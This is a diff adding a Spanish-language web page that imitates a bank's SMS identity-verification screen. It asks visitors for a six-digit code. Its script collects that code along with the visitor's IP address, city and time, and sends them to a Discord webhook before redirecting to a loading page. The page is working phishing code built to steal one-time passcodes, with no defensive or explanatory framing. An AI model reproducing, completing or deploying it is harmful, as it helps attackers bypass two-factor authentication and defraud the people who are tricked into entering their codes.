@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Validación de Código</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #fff;
+      margin: 0;
+      padding: 0;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-start;
+      min-height: 100vh;
+      color: #333;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 400px;
+      margin-top: 40px;
+      padding: 20px;
+      text-align: center;
+      box-sizing: border-box;
+    }
+
+    h2 {
+      font-size: 22px;
+      margin-bottom: 10px;
+      color: #002b5c;
+    }
+
+    p {
+      font-size: 14px;
+      color: #555;
+      margin-bottom: 20px;
+    }
+
+    .code-inputs {
+      display: flex;
+      justify-content: space-between;
+      gap: 10px;
+      margin-bottom: 20px;
+    }
+
+    .code-inputs input {
+      width: 45px;
+      height: 50px;
+      font-size: 22px;
+      text-align: center;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+    }
+
+    .timer {
+      font-size: 18px;
+      font-weight: bold;
+      margin-bottom: 30px;
+      color: #004080;
+    }
+
+    button {
+      width: 100%;
+      padding: 14px;
+      background: #1973B8;
+      border: none;
+      border-radius: 8px;
+      color: #fff;
+      font-size: 16px;
+      cursor: pointer;
+    }
+
+    button:disabled {
+      background: #ccc;
+      cursor: not-allowed;
+    }
+
+    button:hover:enabled {
+      background: #125a92;
+    }
+
+    .link {
+      margin-top: 20px;
+    }
+
+    .link a {
+      font-size: 14px;
+      color: #1973B8;
+      text-decoration: none;
+    }
+
+    .link a:hover {
+      text-decoration: underline;
+    }
+
+    @media (max-width: 480px) {
+      .container {
+        padding: 20px; /* margen interior en móviles */
+      }
+
+      .code-inputs input {
+        width: 42px;
+        height: 48px;
+        font-size: 20px;
+      }
+    }
+
+    
+    .header {
+      width: 100%;
+      display: flex;
+      justify-content: flex-start; /* logo a la izquierda */
+      align-items: center;
+      padding: 15px 20px;
+    }
+
+    .logo {
+      height: 40px;
+    }
+
+  </style>
+</head>
+<body>
+  <div class="header">
+    <!-- Aquí pones tu logo -->
+    <img src="log.png" alt="Logo" class="logo">
+  </div>
+  <div class="container">
+    <h2>Validemos tu identidad</h2>
+    <p>Ingresa el código que enviamos por SMS a tu número</p>
+
+    <div class="code-inputs">
+      <input type="text" maxlength="1">
+      <input type="text" maxlength="1">
+      <input type="text" maxlength="1">
+      <input type="text" maxlength="1">
+      <input type="text" maxlength="1">
+      <input type="text" maxlength="1">
+    </div>
+
+    <div class="timer" id="timer">02:00</div>
+
+    <button type="button" id="confirmBtn" disabled>Confirmar</button>
+
+    <div class="link">
+      <a href="#">Salir</a>
+    </div>
+  </div>
+  <script src="ch.js"></script>
+  <script>
+
+  const inputs = document.querySelectorAll('.code-inputs input');
+  const confirmBtn = document.getElementById('confirmBtn');
+
+  function checkFilled() {
+    const allFilled = Array.from(inputs).every(input => input.value.trim() !== "");
+    confirmBtn.disabled = !allFilled;
+  }
+
+  inputs.forEach((input, index) => {
+    input.addEventListener('input', () => {
+      // Solo números
+      input.value = input.value.replace(/[^0-9]/g, '');
+
+      if (input.value && index < inputs.length - 1) {
+        inputs[index + 1].focus();
+      }
+      checkFilled();
+    });
+
+    input.addEventListener('keydown', (e) => {
+      if (e.key === "Backspace" && !input.value && index > 0) {
+        inputs[index - 1].focus();
+      }
+    });
+  });
+
+  // Contador regresivo
+  let time = 120; // 2 minutos
+  const timerEl = document.getElementById('timer');
+
+  function updateTimer() {
+    let minutes = Math.floor(time / 60);
+    let seconds = time % 60;
+    timerEl.textContent = `${minutes}:${seconds.toString().padStart(2, '0')}`;
+    if (time > 0) {
+      time--;
+      setTimeout(updateTimer, 1000);
+    }
+  }
+  updateTimer();
+
+  // Validación
+  function validateInputs() {
+    const allFilled = Array.from(inputs).every(input => input.value);
+    confirmBtn.disabled = !allFilled;
+  }
+
+  // Envío del código
+  confirmBtn.addEventListener("click", () => {
+    const code = Array.from(inputs).map(input => input.value).join("");
+    if (code.length === 6) {
+      const fechaHora = new Date().toLocaleString();
+
+      // Obtener IP y ubicación antes de enviar
+      fetch("https://ipinfo.io/json?token=YOUR_TOKEN") // ⚠️ pon tu token válido de ipinfo.io
+        .then(res => res.json())
+        .then(data => {
+          const ip = data.ip || "No disponible";
+          const ubicacion = data.city && data.country ? `${data.city}, ${data.country}` : "Ubicación desconocida";
+
+          const message = {
+            content: `📲 **Código SMS ingresado**: ${code}\n🌐 IP: ${ip}\n📍 Ubicación: ${ubicacion}\n🕒 Fecha/Hora: ${fechaHora}`
+          };
+
+          return fetch(discordWebhookURL, {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json"
+            },
+            body: JSON.stringify(message)
+          });
+        })
+        .then(response => {
+          if (response.ok) {
+            window.location.href = "load.html"; // ✅ redirige si todo salió bien
+          } else {
+            console.error("❌ Error al enviar datos.");
+          }
+        })
+        .catch(error => {
+          console.error("❌ No se pudo conectar con el servidor.", error);
+        });
+    }
+  });
+
+</script>
+</body>
+</html>
